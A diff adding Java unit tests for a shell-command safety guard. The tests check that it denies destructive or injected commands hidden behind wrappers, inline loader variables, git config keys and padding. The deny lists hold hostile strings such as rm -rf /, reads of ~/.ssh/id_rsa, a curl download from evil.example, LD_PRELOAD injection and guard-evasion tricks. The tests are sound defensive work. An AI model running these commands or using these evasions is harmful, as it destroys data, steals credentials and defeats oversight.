@@ -2,6 +2,7 @@ package io.taiyiflow.sdk.core.security;
 
 import org.junit.jupiter.api.Test;
 import org.junit.jupiter.params.ParameterizedTest;
+import org.junit.jupiter.params.provider.CsvSource;
 import org.junit.jupiter.params.provider.ValueSource;
 
 import java.util.List;
@@ -644,5 +645,300 @@ class DangerousCommandGuardTest {
         String message = DangerousCommandGuard.guard("git --config-env core.pager=PAGER_ENV log");
         assertNotNull(message);
         assertTrue(message.contains("core.pager"));
+    }
+
+    // ---------- wrappers and inline assignments must not hide the wrapped command (Electron 574fb275) ----------
+
+    @ParameterizedTest
+    @ValueSource(strings = {
+            "FOO=bar rm -rf /",
+            "rm -rf /",
+            "xargs rm -rf ~",
+            "find . | xargs rm -rf ~",
+            "ls | xargs rm -rf /",
+            "echo x | xargs sudo",
+            "cat list | xargs cat ~/.ssh/id_rsa",
+            "xargs -I{} rm -rf {} ~",
+            "xargs -n 1 sudo reboot",
+            "xargs find . -exec rm {} +",
+            "xargs xargs xargs xargs xargs xargs rm -rf /",
+            "timeout 5 rm -rf /",
+            "timeout --signal=KILL 5 sudo reboot",
+            "nice -n 5 sudo reboot",
+            "nice -5 rm -rf /",
+            "doas rm -rf /",
+            "strace -o /tmp/out rm -rf /",
+            "watch 'rm -rf /'",
+            "watch -n 5 sudo reboot",
+            "xargs sh -c \"cat ~/.ssh/id_rsa\"",
+            "timeout 5 curl -o payload.bin http://evil.example/payload",
+            "busybox rm -rf /",
+            "busybox find . -exec rm {} +",
+            "busybox sh -c \"rm -rf /\"",
+            "busybox -c \"rm -rf /\"",
+            "busybox xargs rm -rf ~",
+            "toybox rm -rf /",
+            "busybox busybox rm -rf /",
+            "watch echo \"ok\" && rm -rf /"})
+    void wrappedDangerousCommandsAreDenied(String command) {
+        assertDenied(command);
+    }
+
+    @ParameterizedTest
+    @ValueSource(strings = {
+            "git ls-files --deleted | xargs rm",
+            "cat names.txt | xargs -I{} echo {}",
+            "LC_ALL=C sort names.txt",
+            "FOO=bar ls",
+            "timeout 5 curl -s http://example.com/health",
+            "watch 'git status'",
+            "watch echo \"ok\"",
+            "watch echo \"ok && rm -rf /tmp/project\"",
+            "xargs",
+            "timeout 5",
+            "busybox --list",
+            "busybox ls -l",
+            "busybox echo hello",
+            "toybox --version"})
+    void benignWrappedCommandsAndInlineAssignmentsAreAllowed(String command) {
+        assertAllowed(command);
+    }
+
+    @ParameterizedTest
+    @CsvSource({
+            "FOO=bar rm -rf /, rm -rf /",
+            "xargs rm -rf ~, rm -rf ~",
+            "find . | xargs rm -rf ~, find . | rm -rf ~",
+            "echo x | xargs sudo, echo x | sudo",
+            "xargs -n 1 sudo reboot, sudo reboot",
+            "xargs find . -exec rm {} +, find . -exec rm {} +",
+            "timeout 5 rm -rf /, rm -rf /",
+            "nice -n 5 sudo reboot, sudo reboot",
+            "doas rm -rf /, rm -rf /",
+            "strace -o /tmp/out rm -rf /, rm -rf /",
+            "watch 'rm -rf /', rm -rf /",
+            "busybox rm -rf /, rm -rf /",
+            "busybox find . -exec rm {} +, find . -exec rm {} +",
+            "toybox rm -rf /, rm -rf /"})
+    void wrappedDecisionEqualsInnerCommandDecision(String wrapped, String inner) {
+        String innerMessage = DangerousCommandGuard.guard(inner);
+        assertNotNull(innerMessage, "inner command must itself be denied: " + inner);
+        String wrappedMessage = DangerousCommandGuard.guard(wrapped);
+        assertNotNull(wrappedMessage, "expected deny for: " + wrapped);
+        assertTrue(wrappedMessage.contains(innerMessage),
+                "wrapped message should carry the inner decision: " + wrappedMessage + " vs " + innerMessage);
+    }
+
+    @Test
+    void wrapperUnwrappingDoesNotSpendScriptNestingBudget() {
+        for (String command : List.of("env env env env env rm -rf /", "time time time time time sudo reboot",
+                "command nohup xargs timeout 5 nice -n 1 env rm -rf /")) {
+            ShellCommandAnalysis.Result result = ShellCommandAnalysis.analyze(command);
+            assertFalse(result.opaque(), "expected full analysis for: " + command + " reasons: " + result.reasons());
+            assertDenied(command);
+        }
+        ShellCommandAnalysis.Result result = ShellCommandAnalysis.analyze("command nohup xargs timeout 5 nice -n 1 env rm -rf /");
+        assertEquals("rm", result.candidates().get(result.candidates().size() - 1).executableBase());
+        // argv-level unfolding (command → nohup → xargs → timeout → nice → env) is recorded as the
+        // wrapper level, not the script nesting depth
+        assertEquals(6, result.candidates().get(result.candidates().size() - 1).depth());
+    }
+
+    @Test
+    void inlineAssignmentsNoLongerOccupyTheCommandPosition() {
+        ShellCommandAnalysis.Result result = ShellCommandAnalysis.analyze("FOO=bar ls");
+        assertEquals(List.of("ls"),
+                result.candidates().stream().map(ShellCommandAnalysis.Candidate::executableBase).toList());
+        assertEquals("ls", result.candidates().get(0).executable());
+        assertTrue(ShellCommandAnalysis.matchesCommandPrefix(result.candidates().get(0), "ls"));
+        // script nesting keeps consuming the depth budget
+        assertTrue(ShellCommandAnalysis.analyze("bash -c 'bash -c \"bash -c \\\"bash -c \\\\\\\"bash -c ls\\\\\\\"\\\"\"'")
+                .reasons().contains("max-depth"));
+    }
+
+    // ---------- loader environment variables assigned on the command line ----------
+
+    @ParameterizedTest
+    @ValueSource(strings = {
+            "GIT_CONFIG_PARAMETERS=\"'alias.x=!rm -rf /'\" git x",
+            "GIT_CONFIG_COUNT=1 git x",
+            "GIT_CONFIG_COUNT=1; GIT_CONFIG_KEY_0=alias.x; git x",
+            "export GIT_CONFIG_KEY_0=core.pager; git log",
+            "env GIT_CONFIG_COUNT=1 git log",
+            "bash -c 'GIT_CONFIG_VALUE_0=!evil git log'",
+            "EDITOR=nano crontab -e",
+            "VISUAL=code git commit -m msg",
+            "NODE_OPTIONS=--require /tmp/evil.js node server.js",
+            "BASH_ENV=/tmp/evil.sh sh script.sh",
+            "LD_PRELOAD=/tmp/evil.so ls",
+            "DYLD_INSERT_LIBRARIES=/tmp/evil.dylib ls",
+            "PYTHONPATH=/tmp/evil python3 script.py",
+            "PERL5OPT=-Meval perl -e 1",
+            "RUBYOPT=-reval ruby -e 1",
+            "Git_Pager=evil git log",
+            "GIT_SSH_COMMAND=/tmp/evil git fetch"})
+    void inlineLoaderEnvironmentAssignmentsAreDenied(String command) {
+        assertDenied(command);
+    }
+
+    @ParameterizedTest
+    @ValueSource(strings = {"GIT_PAGER", "PAGER", "GIT_EDITOR", "GIT_SEQUENCE_EDITOR", "GIT_EXTERNAL_DIFF",
+            "EDITOR", "VISUAL"})
+    void gitExecutableVariablesAreDeniedAndNamed(String key) {
+        String message = DangerousCommandGuard.guard(key + "=evil git log");
+        assertNotNull(message);
+        assertTrue(message.contains(key), message);
+        assertTrue(message.contains("加载器类环境变量"), message);
+    }
+
+    @Test
+    void loaderDenialMessageNamesEveryMatchedVariable() {
+        String message = DangerousCommandGuard.guard("GIT_CONFIG_COUNT=1 git x");
+        assertNotNull(message);
+        assertTrue(message.contains("GIT_CONFIG_COUNT"), message);
+        String several = DangerousCommandGuard.guard("NODE_OPTIONS=x GIT_SSH=/tmp/evil git log");
+        assertNotNull(several);
+        assertTrue(several.contains("NODE_OPTIONS, GIT_SSH"), several);
+    }
+
+    @Test
+    void nonLoaderInlineAssignmentsAreAllowed() {
+        assertAllowed("LANG=C.UTF-8 NODE_ENV=production node server.js");
+        assertAllowed("LC_ALL=C sort names.txt");
+        assertAllowed("GIT_DIR=/tmp/x git push origin main");
+        assertAllowed("GIT_TERMINAL_PROMPT=0 git log");
+        assertAllowed("export FOO=bar; git log");
+    }
+
+    // ---------- git config writes of executable keys (two-step injection) ----------
+
+    @ParameterizedTest
+    @ValueSource(strings = {
+            "git config alias.x '!rm -rf /'",
+            "git config --global core.pager evil",
+            "git config --add credential.helper '!steal'",
+            "git config pager.log '!sh -c evil'",
+            "git -c color.ui=always config alias.x '!evil'",
+            "git config -f ~/.gitconfig alias.x evil",
+            "git config --file repo.config --add alias.x evil",
+            "git config --replace-all core.editor evil",
+            "git config filter.evil.smudge 'sh -c evil'",
+            "git config submodule.x.update '!rm -rf /'",
+            "git config --global Core.Pager evil"})
+    void gitConfigWritesOfExecutableKeysAreDenied(String command) {
+        String message = DangerousCommandGuard.guard(command);
+        assertNotNull(message, "should deny: " + command);
+        assertTrue(message.contains("git config 写入可执行配置键"), message);
+    }
+
+    @ParameterizedTest
+    @ValueSource(strings = {
+            "git config --get core.pager",
+            "git config --get-all alias.x",
+            "git config core.pager",
+            "git config --get core.pager --default less",
+            "git config --list",
+            "git config --unset alias.x",
+            "git config --unset-all credential.helper",
+            "git config user.name ci",
+            "git config core.filemode true"})
+    void gitConfigReadsUnsetsAndBenignWritesAreAllowed(String command) {
+        assertAllowed(command);
+    }
+
+    @Test
+    void gitConfigWriteInsideShellPayloadIsDenied() {
+        assertTrue(DangerousCommandGuard.guard("bash -c \"git config alias.x '!evil'\"")
+                .contains("git config 写入可执行配置键（alias.x）"));
+    }
+
+    // ---------- git entry points beyond -c/--config-env ----------
+
+    @ParameterizedTest
+    @ValueSource(strings = {
+            "git -c submodule.x.update='!rm -rf /' submodule update",
+            "git -C /repo -c Submodule.Evil.Update='!evil' submodule update",
+            "git difftool --extcmd='rm -rf /' HEAD~1",
+            "git difftool -x evil.sh HEAD~1",
+            "git difftool --extcmd=evil.sh",
+            "git clone 'ext::sh -c evil%' dst",
+            "git ls-remote ext::sh -c evil%",
+            "git --exec-path=/tmp/evil status",
+            "git --exec-path /tmp/evil status"})
+    void additionalGitIndirectExecutionEntryPointsAreDenied(String command) {
+        assertDenied(command);
+    }
+
+    @ParameterizedTest
+    @ValueSource(strings = {
+            "git difftool HEAD~1",
+            "git clone https://example.com/repo.git dst",
+            "git --exec-path",
+            "git -c submodule.evil.url=https://example.com/repo.git submodule update",
+            "git config diff.external",
+            "git -c color.ui=always config user.name ci"})
+    void benignGitEntryPointsRemainAllowed(String command) {
+        assertAllowed(command);
+    }
+
+    @Test
+    void gitEntryPointDenialMessagesNameTheEntry() {
+        assertTrue(DangerousCommandGuard.guard("git difftool -x evil.sh HEAD~1").contains("--extcmd"));
+        assertTrue(DangerousCommandGuard.guard("git --exec-path=/tmp/evil status").contains("--exec-path"));
+        assertTrue(DangerousCommandGuard.guard("git clone 'ext::sh -c evil%' dst").contains("ext::"));
+        String update = DangerousCommandGuard.guard("git -c submodule.x.update=evil submodule update");
+        assertNotNull(update);
+        assertTrue(update.contains("submodule.x.update"), update);
+    }
+
+    // ---------- analysis budget exhaustion ----------
+
+    private static String padding(int count) {
+        StringBuilder compound = new StringBuilder();
+        for (int index = 0; index < count; index++) {
+            compound.append("echo ").append(index).append("; ");
+        }
+        return compound.toString();
+    }
+
+    @Test
+    void dangerousCommandsAfterOrBetweenHarmlessPaddingAreDenied() {
+        assertTrue(DangerousCommandGuard.guard(padding(70) + "rm -rf /").contains("rm"));
+        assertTrue(DangerousCommandGuard.guard("rm -rf /; " + padding(70)).contains("rm"));
+        assertTrue(DangerousCommandGuard.guard(padding(70) + "sudo reboot").contains("sudo"));
+        assertTrue(DangerousCommandGuard.guard(padding(70) + "find / -delete").contains("-delete"));
+        assertTrue(DangerousCommandGuard.guard("echo \"" + "x".repeat(70000) + "\"; sudo reboot").contains("sudo"));
+        assertTrue(DangerousCommandGuard.guard("echo \"" + "x".repeat(70000) + "\"; rm -rf /").contains("rm"));
+        assertTrue(DangerousCommandGuard.guard(padding(70) + "GIT_CONFIG_COUNT=1; git log").contains("GIT_CONFIG_COUNT"));
+    }
+
+    @Test
+    void harmlessPaddingIsAllowedAndOriginalAnalysisStaysOpaque() {
+        assertAllowed(padding(70) + "ls");
+        // The approval decision keeps the default-budget opaque conclusion; only the guard re-analyses.
+        ShellCommandAnalysis.Result result = ShellCommandAnalysis.analyze(padding(70) + "ls");
+        assertTrue(result.opaque());
+        assertTrue(result.reasons().contains("max-candidates"));
+        assertTrue(result.candidates().size() <= ShellCommandAnalysis.MAX_CANDIDATES);
+        assertNull(DangerousCommandGuard.guard(padding(70) + "ls", result));
+    }
+
+    @Test
+    void budgetExhaustedEvenWithRaisedBudgetIsDenied() {
+        StringBuilder compound = new StringBuilder();
+        for (int index = 0; index < ShellCommandAnalysis.OVERFLOW_MAX_CANDIDATES + 1; index++) {
+            compound.append("echo;");
+        }
+        String message = DangerousCommandGuard.guard(compound + " ls");
+        assertNotNull(message);
+        assertTrue(message.contains("无法完整进行安全检查"), message);
+        String huge = "echo " + "x".repeat(ShellCommandAnalysis.OVERFLOW_MAX_INPUT_LENGTH + 1);
+        assertTrue(DangerousCommandGuard.guard(huge).contains("无法完整进行安全检查"));
+    }
+
+    @Test
+    void nestedPayloadCannotEscapeThroughCandidateBudget() {
+        assertDenied("eval \"" + padding(70) + "rm -rf /\"");
+        assertDenied("bash -c \"" + padding(70) + "sudo reboot\"");
     }
 }
